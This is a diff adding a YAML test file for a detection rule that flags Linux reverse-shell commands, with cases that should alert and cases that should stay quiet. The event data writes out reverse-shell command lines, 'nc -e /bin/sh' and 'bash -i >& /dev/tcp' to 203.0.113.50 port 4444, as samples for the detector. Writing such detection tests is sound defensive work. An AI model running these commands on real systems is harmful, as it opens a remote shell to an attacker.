@@ -1,0 +1,16 @@
+rule: lnx-reverse-shell-command
+cases:
+  - name: bash -i >& /dev/tcp from the web server account fires
+    expect: alert
+    events: [{sample: linux/auditd_reverse_shell.audit}]
+  - name: netcat -e fires
+    expect: alert
+    events:
+      - event: {log_type: auditd, hostname: web01, user: '33', parsed_fields: {sigma_category: process_creation, os: linux, Image: /usr/bin/nc.traditional, CommandLine: 'nc -e /bin/sh 203.0.113.50 4444'}}
+  - name: a backup tar run through bash -c stays quiet
+    expect: no_alert
+    events: [{sample: linux/auditd_bash_script.audit}]
+  - name: the same command line on a Windows host is out of scope
+    expect: no_alert
+    events:
+      - event: {log_type: sysmon, parsed_fields: {sigma_category: process_creation, os: windows, CommandLine: 'bash -i >& /dev/tcp/203.0.113.50/4444 0>&1'}}
